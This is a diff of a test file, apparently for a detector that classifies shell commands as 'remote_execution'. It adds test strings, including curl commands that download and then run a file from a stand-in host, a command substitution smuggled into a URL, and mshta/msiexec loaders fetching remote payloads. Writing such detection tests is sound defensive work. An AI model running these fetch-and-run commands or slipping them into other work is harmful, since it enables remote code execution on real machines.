@@ -415,6 +415,9 @@ _PAD = "a" * 600
         ('curl -o a ""http://x.example/a&./a""', "remote_execution"),
         ("curl -o a ''http://x.example/a&./a''", "remote_execution"),
         ('curl -o a \\"http://x.example/a&./a\\"', "remote_execution"),
+        # An unbalanced earlier quote, or a substitution inside the URL.
+        ("curl -o a 'x \"http://x.example/a&./a\" '", "remote_execution"),
+        ('curl -o a "http://x.example/$(sh a)&b=1"', "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
         ("msiexec.exe /i http://x.example/a.msi", "remote_execution"),
